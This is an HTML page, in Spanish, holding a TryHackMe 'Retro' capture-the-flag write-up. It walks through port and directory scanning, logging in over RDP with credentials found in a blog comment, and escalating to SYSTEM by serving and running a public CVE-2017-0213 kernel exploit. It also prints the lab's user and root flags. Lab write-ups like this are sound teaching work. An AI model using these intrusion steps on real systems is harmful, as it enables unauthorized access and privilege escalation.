@@ -1,0 +1,319 @@
+<!DOCTYPE html>
+
+<!--
+  portfolYOU Jekyll theme by yousinix
+  Free for personal and commercial use under the MIT license
+  https://github.com/yousinix/portfolYOU
+-->
+
+<html lang="en" class="h-100">
+
+<head>
+
+  
+  
+  
+
+  
+
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+
+  <meta property="og:type" content="website">
+  <meta property="og:title" content="Retro - TryHackMe">
+  <meta property="og:description" content="Cybersecurity Researcher, Pentester and Developer.">
+  <meta property="og:image" content="/assets/images/profile.png">
+
+  <title>Retro - TryHackMe</title>
+  <meta name="description" content="Cybersecurity Researcher, Pentester and Developer.">
+
+  <link rel="shortcut icon" type="image/x-icon" href="/assets/favicon.ico">
+
+  <!-- Theme style -->
+  <script src="/assets/js/theme.js"></script>
+
+  <!-- Font Awesome CDN -->
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.15.4/css/all.css">
+
+  <!-- Bootstrap CSS CDN -->
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.0/dist/css/bootstrap.min.css">
+
+  <!-- Animate CSS CDN -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.7.0/animate.css">
+
+  <!-- Custom CSS -->
+  <link rel="stylesheet" href="/assets/css/style.css">
+
+</head>
+
+
+<body class="h-100 d-flex flex-column">
+
+  <main class="flex-shrink-0 container mt-5">
+    <nav class="navbar navbar-expand-lg navbar-themed">
+
+  <a class="navbar-brand" href="/"><h5><b>Dryke</b></h5></a>
+
+  <button class="navbar-toggler" type="button" data-toggle="collapse" data-target="#navbarNavAltMarkup" aria-controls="navbarNavAltMarkup" aria-expanded="false" aria-label="Toggle navigation">
+    <i class="fas fa-1x fa-bars text-themed"></i>
+  </button>
+
+  <div class="collapse navbar-collapse" id="navbarNavAltMarkup">
+    <div class="navbar-nav ml-auto"><a class="nav-item nav-link active" href="/writeups/">Writeups</a>
+
+      <a class="nav-item nav-link " href="/about/">About Me</a>
+
+      
+
+      <a class="nav-item nav-link" href="https://github.com/dryke48" target="_blank">
+        <i class="fab fa-github"></i>
+      </a>
+
+      <span id="theme-toggler" class="nav-item nav-link" role="button" onclick="toggleTheme()"></span>
+    </div>
+  </div>
+
+</nav>
+
+    <div class="col-lg-10 mx-auto mt-5 markdown-body">
+  <div class="writeup-header mb-4">
+
+  <h1>Retro - TryHackMe</h1>
+
+  
+    <p class="text-muted">
+      <i class="far fa-calendar"></i>
+      02/04/2026
+    </p>
+  
+
+  
+    <div class="mb-2">
+      
+        <span class="badge bg-primary">
+          TryHackMe
+        </span>
+      
+    </div>
+  
+
+  
+    <div class="mb-3">
+      
+        <span class="badge bg-secondary">
+          Windows
+        </span>
+      
+        <span class="badge bg-secondary">
+          IIS
+        </span>
+      
+        <span class="badge bg-secondary">
+          RDP
+        </span>
+      
+        <span class="badge bg-secondary">
+          Information Disclosure
+        </span>
+      
+        <span class="badge bg-secondary">
+          CVE-2017-0213
+        </span>
+      
+    </div>
+  
+
+</div>
+
+<div class="writeup-content">
+  <p><img src="/assets/images/thm-writeup-retro/retro_logo.png" alt="Logo Máquina Retro" /></p>
+
+<p>Para resolver Retro se realizó una enumeración web sobre el servidor IIS que permitió obtener credenciales mediante Information Disclosure. Con acceso por <strong><em>RDP</em></strong>, se explotó una vulnerabilidad del kernel (<code class="language-plaintext highlighter-rouge">CVE-2017-0213</code>) para escalar privilegios a <code class="language-plaintext highlighter-rouge">NT AUTHORITY\SYSTEM</code>.</p>
+
+<h2 id="reconocimiento">Reconocimiento</h2>
+
+<p>Primero, realizamos un escaneo con Nmap para descubrir los puertos y servicios que están expuestos en la máquina.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p-</span> <span class="nt">--open</span> <span class="nt">-sVC</span> <span class="nt">--min-rate</span> 5000 <span class="nt">-n</span> <span class="nt">-Pn</span> &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-retro/scanPorts.png" alt="Escaneo puertos Nmap" /></p>
+
+<p>Como podemos ver, nos ha reportado dos puertos abiertos, tanto el puerto 80 corriendo <strong><em>“Microsoft IIS httpd 10.0”</em></strong> como el puerto 3389 corriendo <strong><em>RDP</em></strong> (Remote Desktop Protocol).</p>
+
+<h2 id="enumeración">Enumeración</h2>
+
+<p>Una vez hemos comprobado qué puertos están abiertos y que se está ejecutando en ellos, vamos a indagar más.</p>
+
+<p>Primero, el puerto 3389 RDP es un protocolo que nos permite acceder mediante una interfaz gráfica al equipo víctima, pero no podemos acceder ya que necesitamos credenciales válidas.</p>
+
+<p>Luego está en el puerto 80 corriendo un servidor http IIS de Microsoft, esta es la ruta más directa para comprometer el equipo. Para ello, accedemos al servidor mediante el navegador.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-retro/accesoServerIIS.png" alt="Acceso servidor Microsoft IIS" /></p>
+
+<p>Al acceder a dicha url, podemos ver correctamente el servidor Microsoft IIS. Ya que no hay una vía de ataque evidente, vamos a hacer descubrimientos de directorios en el servidor. Para ello, utilizaremos la herramienta Gobuster que nos reportará que directorios válidos podemos acceder.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>gobuster <span class="nb">dir</span> <span class="nt">-w</span> /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt <span class="nt">-u</span> http://&lt;IP victima&gt;/ <span class="nt">-t</span> 100 <span class="nt">-r</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-retro/gobusterServerIIS.png" alt="Enumerar Gobuster servidor IIS" /></p>
+
+<p>Nos ha reportado dos directorios accesibles; <strong><em>retro</em></strong> y <strong><em>Retro</em></strong>. Al acceder al directorio <code class="language-plaintext highlighter-rouge">/retro</code>, vemos un portal de videojuegos retro donde puedes hacer posts de tus videojuegos favoritos.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/retro/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-retro/directorioRetroIIS.png" alt="Directorio Retro Servidor IIS" /></p>
+
+<p>Investigando en el portal, podemos ver un usuario llamado <strong><em>Wade</em></strong> que ha estado posteando varios articulos.</p>
+
+<p><img src="/assets/images/thm-writeup-retro/usernameWade.png" alt="Username Wade" /></p>
+
+<p>Si accedemos a su perfil, podemos ver todos los posts que ha subido.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/retro/index.php/author/wade/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-retro/postsWade.png" alt="Posts Wade" /></p>
+
+<p>Revisando todos los posts de <strong><em>Wade</em></strong>, lo único que se puede destacar es, al acceder al post <code class="language-plaintext highlighter-rouge">Ready Player One</code>, podemos ver un comentario del propio usuario diciendo <code class="language-plaintext highlighter-rouge">"Dejando una nota en caso de que se me olvide como se deletrea: parzival"</code>.</p>
+
+<p><img src="/assets/images/thm-writeup-retro/passwordWade.png" alt="Password Wade" /></p>
+
+<h2 id="explotación">Explotación</h2>
+
+<p>Al tener estos datos del usuario <strong><em>Wade</em></strong>, probamos las credenciales obtenidas para acceder al equipo mediante el protocolo RDP del puerto 3389: <code class="language-plaintext highlighter-rouge">wade:parzival</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo </span>xfreerdp /u:wade /p:parzival /v:&lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-retro/accesoRDP.png" alt="Acceso RDP" /></p>
+
+<p>Como podemos ver, hemos accedido correctamente al equipo víctima, con el usuario <strong><em>Wade</em></strong>, mediante las credenciales obtenidas en la enumeración del servidor web IIS.</p>
+
+<p>En el directorio <code class="language-plaintext highlighter-rouge">Desktop</code>, podemos visualizar la flag del usuario en el archivo <code class="language-plaintext highlighter-rouge">user.txt</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>3b99fbdc6d430bfb51c72c651a261927
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-retro/flagUsuario.png" alt="Flag Usuario" /></p>
+
+<h2 id="post-explotación">Post-explotación</h2>
+
+<p>Ahora que tenemos acceso al equipo víctima, solo debemos de elevar nuestros privilegios al usuario <code class="language-plaintext highlighter-rouge">NT AUTHORITY\SYSTEM</code>, ya que el usuario <strong><em>Wade</em></strong> no tiene permisos de Administrador.</p>
+
+<p>Analizando la máquina, podemos ver que se ha intentado acceder por la vulnerabilidad <code class="language-plaintext highlighter-rouge">CVE-2019-1388</code>, aprovechando el binario <strong><em>hhupd.exe</em></strong>: <code class="language-plaintext highlighter-rouge">"vulnerabilidad de bypass de UAC que permite ejecutar código con privilegios elevados mediante la interacción con certificados"</code>. Pero esta vía de ataque resulta ser bastante poco efectiva, ya que esta máquina no funciona correctamente y no nos permite abrir dicho certificado con el navegador <strong><em>Internet Explorer</em></strong>, por lo que se descarta esta vía de ataque.</p>
+
+<p><img src="/assets/images/thm-writeup-retro/cveHHUDP.png" alt="CVE HHUDP" /></p>
+
+<p>Investigando el sistema, identificamos una vulnerabilidad en el kernel de <strong><em>Windows Server 2016 versión 1607</em></strong> (<code class="language-plaintext highlighter-rouge">CVE-2017-0213</code>). Esta vulnerabilidad permite la elevación de privilegios mediante la ejecución de un binario especialmente diseñado, lo que nos permite escalar privilegios hasta <code class="language-plaintext highlighter-rouge">NT AUTHORITY\SYSTEM</code>.</p>
+
+<p>Existe un exploit para explotar dicha vulnerabilidad en GitHub. Nos descargamos el comprimido llamado <code class="language-plaintext highlighter-rouge">CVE-2017-0213_x64.zip</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>https://github.com/SecWiki/windows-kernel-exploits/tree/master/CVE-2017-0213
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-retro/githubCVE.png" alt="GitHub CVE" /></p>
+
+<p>Descomprimimos dicho archivo para obtener el exploit <code class="language-plaintext highlighter-rouge">CVE-2017-0213_x64.exe</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>unzip CVE-2017-0213_x64.zip
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-retro/ejecutableCVE.png" alt="Ejecutable CVE" /></p>
+
+<p>Luego, solo nos faltaría descargar dicho exploit en la máquina víctima. Para ello, ejecutamos un servidor web mediante <code class="language-plaintext highlighter-rouge">python3</code> para compartirlo (importante ejecutarlo en el mismo directorio donde está almacenado el exploit).</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>python3 <span class="nt">-m</span> http.server 80
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-retro/python3Web.png" alt="Python3 Web" /></p>
+
+<p>En la máquina víctima, abrimos el navegador e introducimos la ip de nuestra máquina atacante. Nos descargamos dicho exploit y se nos almacenará en la carpeta <code class="language-plaintext highlighter-rouge">Downloads\</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP atacante&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-retro/descargaExploit.png" alt="Descarga Exploit" /></p>
+
+<p>Una vez descargado, ejecutamos dicho exploit y se nos abrirá la shell con permisos de <code class="language-plaintext highlighter-rouge">NT AUTHORITY\SYSTEM</code>, es decir, somos Administradores.</p>
+
+<p><img src="/assets/images/thm-writeup-retro/ejecutarExploit.png" alt="Ejecutar Exploit" /></p>
+
+<p><img src="/assets/images/thm-writeup-retro/cmd.png" alt="Cmd" /></p>
+
+<p>Por último, podemos acceder a la flag de Administrador dentro del directorio <code class="language-plaintext highlighter-rouge">Desktop\root.txt</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>7958b569565d7bd88d10c6f22d1c4063
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-retro/flagRoot.png" alt="Flag Root" /></p>
+
+<h2 id="conclusión">Conclusión</h2>
+
+<p>En esta máquina se realizó una enumeración sobre un servidor IIS que permitió identificar información sensible en un portal web, obteniendo credenciales válidas mediante <code class="language-plaintext highlighter-rouge">Information Disclosure</code>. Con estas credenciales se accedió al sistema por <strong><em>RDP</em></strong>. Finalmente, se identificó una vulnerabilidad en el kernel (<code class="language-plaintext highlighter-rouge">CVE-2017-0213</code>) que permitió escalar privilegios hasta <code class="language-plaintext highlighter-rouge">NT AUTHORITY\SYSTEM</code>, comprometiendo completamente la máquina.</p>
+
+</div>
+
+</div>
+  </main>
+  <footer class="mt-auto py-3 text-center">
+
+  <small class="text-muted mb-2">
+    <i class="fas fa-code"></i> with <i class="fas fa-heart"></i>
+    by <strong>Dryke</strong>
+  </small>
+
+  <div class="container-fluid justify-content-center"><a class="social mx-1"  href="mailto:sergiogonzaleznoria48@gmail.com"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#db4437'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fas fa-envelope fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.github.com/dryke48"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#333333'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-github fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.linkedin.com/in/sergio-gonzalez-noria"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#007bb5'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-linkedin-in fa-1x"></i>
+    </a>
+
+</div><small id="attribution">
+    theme <a href="https://github.com/yousinix/portfolYOU">portfolYOU</a>
+  </small>
+
+</footer>
+
+  
+  <!-- GitHub Buttons -->
+<script async defer src="https://buttons.github.io/buttons.js"></script>
+
+<!-- jQuery CDN -->
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.3.1/jquery.min.js"></script>
+
+<!-- Popper.js CDN -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.14.6/umd/popper.min.js"></script>
+
+<!-- Bootstrap JS CDN -->
+<script src="https://stackpath.bootstrapcdn.com/bootstrap/4.3.1/js/bootstrap.min.js"></script>
+
+<!-- wow.js CDN & Activation -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/wow/1.1.2/wow.js"></script>
+<script> new WOW().init(); </script>
+
+<!-- Initialize all tooltips -->
+<script>
+$(function () {
+    $('[data-toggle="tooltip"]').tooltip()
+})
+</script>
+</body>
+
+</html>
